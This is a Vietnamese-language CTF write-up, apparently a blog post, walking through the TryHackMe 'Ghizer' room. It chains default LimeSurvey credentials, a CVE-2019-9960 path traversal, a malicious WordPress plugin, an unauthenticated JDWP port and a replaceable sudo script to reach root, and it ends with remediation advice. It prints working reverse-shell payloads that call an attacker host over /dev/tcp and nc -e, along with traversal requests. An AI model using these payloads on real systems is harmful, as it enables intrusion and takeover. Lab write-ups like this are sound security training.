@@ -1,0 +1,194 @@
+---
+title: 'Ghizer'
+description: 'Một bài walkthrough phòng Ghizer trên TryHackMe — mật khẩu admin LimeSurvey mặc định cộng path traversal khi xuất zip làm lộ credential WordPress, upload plugin độc hại lấy shell, một cổng debug JVM không xác thực leo lên user thứ hai, và một script sudo có thể thay thế kết thúc box bằng quyền root.'
+date: 2026-07-17
+platform: tryhackme
+room: 'Ghizer'
+roomUrl: 'https://tryhackme.com/room/ghizerctf'
+difficulty: medium
+tags:
+  - 'ftp'
+  - 'wordpress'
+  - 'cve'
+  - 'file-upload'
+  - 'lfi'
+  - 'sudo'
+  - 'privesc'
+vulnClasses:
+  - 'weak credentials'
+  - 'arbitrary file read'
+  - 'unrestricted file upload'
+  - 'exposed debug interface'
+  - 'insecure sudo configuration'
+translation: done
+draft: false
+---
+
+## **Ghizer — Một Tính Năng Xuất Khẩo Sát Tải Được Bất Kỳ File Nào, Một Cổng Debug JVM, Và Một Script Sudo Có Thể Thay Thế**
+
+_Một walkthrough của phòng "Ghizer" trên TryHackMe. Một LimeSurvey vẫn còn dùng mật khẩu admin mặc định cho phép kẻ tấn công kích hoạt một path traversal trong tính năng xuất zip và đọc chính file config của app, làm lộ credential WordPress. Một lượt upload plugin độc hại biến đăng nhập đó thành shell, và một cổng debug Java không xác thực trên interface loopback trở thành điểm bám thứ hai. Bước leo quyền cuối cùng đến từ một quy tắc_ _`sudo`_ _chỉ tin đường dẫn file mà không bảo vệ nội dung thật sự nằm trong đó._
+
+> Ghizer là phòng huấn luyện được cấp phép trên TryHackMe; mọi bước dưới đây đều thực hiện trên mục tiêu luyện tập hợp pháp. Flag và các giá trị bị lộ đã được che. Các giá trị hiển thị dạng `<redacted>` là thật trên máy nhưng được giụ kín ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+LimeSurvey 3.15.9 trên cổng 80 vẫn dùng **mật khẩu admin mặc định** → đăng nhập này cộng **CVE-2019-9960** (một path traversal trong tính năng xuất zip `downloadZip`, cảm giác như không cần xác thực) đọc được bất kỳ file nào với quyền web server, gồm chính file `application/config/config.php` của app → config này làm lộ credential cho một site WordPress trên cổng 443 → đăng nhập vào đó và **upload một "plugin" zip độc hại** chứa PHP reverse shell cho thực thi mã với tư cách `www-data` → rà soát các cổng mở thấy một **cổng debug Java (JDWP) chỉ bind interface loopback và không xác thực**; attach `jdb` và gọi `Runtime.exec()` qua nó cho ra shell với tư cách `veronica` (flag 1) → quyền `sudo` duy nhất của `veronica` chạy một **đượng dẫn script cố định** với quyền root, nhưng thư mục chừa script cho phép cô xóa và tạo lại chính file đó — thay nó bằng một dòng lệnh tạo shell, và `sudo` chạy nó với quyền root (flag 2/root).
+
+Bốn lỗ hổng rất khác nhau — mật khẩu mặc định, path traversal, cổng debug mở, và quy tắc sudo kiểm tra đường dẫn thay vì nội dung — nối liền thành một chuỗi hoàn chỉnh.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+```
+
+```text
+21/tcp    open  ftp        vsftpd 3.0.3
+80/tcp    open  http       Apache 2.4.18  -> LimeSurvey
+443/tcp   open  ssl/http   Apache 2.4.18  -> WordPress 5.4.2
+18002/tcp open  java-rmi   Java RMI
+39973/tcp open  java-rmi   Java RMI
+```
+
+FTP anonymous cho đăng nhập nhưng từ chối mọi lệnh liệt kê và tải xuống với "Permission denied" — một ngõ cụt đáng ghi nhận rồi bỏ qua. Hai dịch vụ web trên cổng 80 và 443 mới là bề mặt chính, và các cổng Java RMI gợi ý có một JVM đáng theo dõi khi đã có shell.
+
+### **Lỗ hổng: một mật khẩu được tin tưởng mở khóa một path traversal**
+
+<Callout type="insight">
+
+LimeSurvey 3.15.9 dính **CVE-2019-9960**: tính năng "tải archive" (xuất `.lss`) dựng đượng dẫn từ tham số request `sZip` và không hề kiểm tra nó, nên các đoạn `../` đi thẳng ra ngoài thư mục survey dự kiến. Endpoint này có thể truy cập bằng session admin của chính LimeSurvey — và bản cài này vẫn dùng **credential admin mặc định**, nên không có rào cản thật sự nào giứa một khách viếng thăm ẩn danh và việc đọc file tùy ý với quyền web server.
+
+</Callout>
+
+### **Bước 1 — LimeSurvey: credential admin mặc định + đọc file tùy ý qua CVE-2019-9960**
+
+Gobuster trên cổng 80 xác nhận LimeSurvey và panel admin của nó. Đăng nhập mặc định `admin:password` vẫn dùng được, đủ để kích hoạt traversal. Burp giúp việc này dễ dàng: xuất một survey nào đó sang `.lss`, chặn request "Download archive", và sửa tham số `sZip`:
+
+```text
+GET /index.php/admin/export/sa/downloadZip/?sZip=../application/config/config.php
+```
+
+Kiểm tra nhanh với `/etc/passwd` trước để xác nhận đó là đọc file thật (không phải response cache), rồi đọc đúng mục tiêu — chính file config của app — trả về có cả phần database:
+
+```text
+Anny:<redacted>
+```
+
+Module `auxiliary/scanner/http/limesurvey_zip_traversals` của `metasploit` tự động hóa cùng một traversal và xác nhận qua `/etc/passwd` bằng cùng credential mặc định, với tham số `DEPTH` tùy chỉnh số đoạn `../` cần leo lên.
+
+### **Bước 2 — Đăng nhập WordPress → upload plugin độc hại → shell với** **`www-data`**
+
+Credential lộ ra đăng nhập thẳng vào panel admin WordPress trên cổng 443. Từ đó, con đường kinh điển để thi hành mã là upload plugin: plugin WordPress chỉ là PHP nén zip, và panel admin sẽ sẵn sàng cài đặt nó.
+
+```php
+<?php
+/**
+* Plugin Name: Sa Wordpress Reverse Shell
+* Author: Sa
+*/
+exec("/bin/bash -c 'bash -i >& /dev/tcp/$ATTACKER_IP/4444 0>&1'");
+?>
+```
+
+```text
+zip revshell.zip revshell.php
+# upload revshell.zip qua Plugins -> Add New -> Upload Plugin, rồi activate
+```
+
+Activate plugin thi hành PHP ngay lập tức:
+
+```text
+nc -lvnp 4444
+connect to [$ATTACKER_IP] from (UNKNOWN) [$IP]
+www-data@ubuntu:/var/www/html/wordpress/wp-admin$
+```
+
+### **Bước 3 — một cổng debug JVM không xác thực biến thành shell với** **`veronica`**
+
+`netstat -tulp` từ shell `www-data` lộ ra một cổng không có trong kết quả nmap ban đầu — `18001`, chỉ bind interface loopback. Đó là dấu hiệu của một **cổng JDWP (Java Debug Wire Protocol)**: giao thức debug từ xa của Java, vốn **không có xác thực theo mặc định**. Bất kỳ ai tiếp cận được nó cũng có thể attach debugger và chạy mã tùy ý trong JVM.
+
+<Callout type="insight">
+
+JDWP được thiết kế cho một máy dev tin cậy, không phải một dịch vụ mạng. Attach bằng `jdb` cho phép đặt breakpoint trên bất kỳ class đã load, và khi thi hành dừng lại ở đó, bạn có thể đánh giá bằng biểu thức tùy ý — kể cả `new java.lang.Runtime().exec(...)`. Không đăng nhập, không token: khả năng truy cập được là điều kiện duy nhất.
+
+</Callout>
+
+```text
+jdb -attach 127.0.0.1:18001
+> classes
+...
+> stop in org.apache.logging.log4j.core.util.WatchManager$WatchRunnable.run()
+Breakpoint hit: ...
+> print new java.lang.Runtime().exec("nc $ATTACKER_IP 1337 -e /bin/sh")
+```
+
+```text
+nc -lvnp 1337
+id
+uid=1000(veronica) gid=1000(veronica) groups=...,sudo,...
+cat user.txt
+THM{<redacted>}
+```
+
+### **Bước 4 — một quy tắc sudo kiểm tra đường dẫn, không kiểm tra nội dung**
+
+```text
+veronica@ubuntu:~$ sudo -l
+(root : root) NOPASSWD: /usr/bin/python3.5 /home/veronica/base.py
+```
+
+`base.py` thuộc sồ hữu root và chỉ đọc đối với `veronica` — nhưng không có gì cản cô xóa nó và viết một file mới đúng tại đượng dẫn đó:
+
+```text
+rm -rf /home/veronica/base.py
+echo "import pty;pty.spawn('/bin/bash')" > /home/veronica/base.py
+sudo /usr/bin/python3.5 /home/veronica/base.py
+```
+
+```text
+root@ubuntu:~# cat root.txt
+THM{<redacted>}
+```
+
+`sudo` chỉ bao giờ kiểm tra đường dẫn có khớp — chưa bao giờ kiểm tra file tại đường dẫn đó có còn là file mà quản trị viên muốn hay không.
+
+Mật khẩu LimeSurvey mặc định → đọc file qua CVE-2019-9960 → lộ credential WordPress → shell qua upload plugin → JDWP không xác thực → `sudo` trên script có thể thay thế → root.
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`) chỉ riêng cho giai đoạn đầu, và chuỗi này kết thúc ở root đầy đủ:
+
+- **Một mật khẩu admin mặc định** là thứ duy nhất ngăn giữa một khách viếng thăm ẩn danh và một CVE đọc file đã biết.
+- **Đọc file tùy ý với quyền web server** làm lộ credential cho một ứng dụng hoàn toàn khác.
+- **Một giao thức debug không xác thực truy cập được từ web shell** cho thi hành mã tùy ý trong tiến trình của một user khác mà không cần exploit — chỉ cần một debugger.
+- **Một quy tắc** **`sudo`** **neo vào đường dẫn** thay vì một binary được xác minh cho phép user quyền thấp thay thế code của mình để root chạy.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Đổi credential mặc định trên mọi panel admin**, và patch LimeSurvey lên sau 3.15.9+190214 để đóng CVE-2019-9960; validate và canonicalize mọi đượng dẫn dựng từ tham số request trước khi dùng trong `downloadZip` hay tương tự.
+2. **Giới hạn upload plugin/theme chỉ cho admin đáng tin cậy**, và coi tính năng upload trên panel admin như là thi hành mã — vì đúng là như vậy.
+3. **Không bao giờ expose cổng JDWP/debug, kể cả trên interface loopback, ra ngoài máy dev.** Nếu cần debug từ xa, hãy bind vào interface chỉ-loopback _và_ yêu cầu xác thực, hoặc tunnel qua một kênh đã xác thực.
+4. **Neo quy tắc** **`sudo`** **vào binary mà user đích không thể sửa hoặc thay thế**, bao gồm cả quyền của thư mục cha — không chỉ chuỗi đượng dẫn.
+
+</Callout>
+
+### **Điểm rút ra**
+
+- **Một mật khẩu mặc định biến mọi CVE phía sau thành một chiến thắng miễn phí.** Vệ sinh credential là bước sửa đặt đầu tiên, không phải cuối cùng.
+- **Lỗi đọc file là công cụ tìm credential.** File đáng đọc đầu tiên luôn là file config của chính ứng dụng.
+- **Một giao thức debug không xác thực là một remote shell chờ sẵn** — "chỉ chạy trên interface loopback" không giúp được gì khi kẻ tấn công đã có điểm bám chính là interface loopback đó.
+- **Kết quả** **`sudo -l`** **chỉ mô tả một đượng dẫn, không phải một bảo đảm.** Nếu user chạy lệnh cũng viết được file tại đượng dẫn đó, quy tắc này trao thẳng quyền root.
+
+Cảm ơn bạn đã đọc. Ghizer nối liền một mật khẩu mặc định cũ, một CVE đã biết, một giao thức debug bị expose, và một quy tắc `sudo` cẩu thả thành một chuỗi hoàn chỉnh từ ẩn danh đến root qua hai ứng dụng web khác nhau.
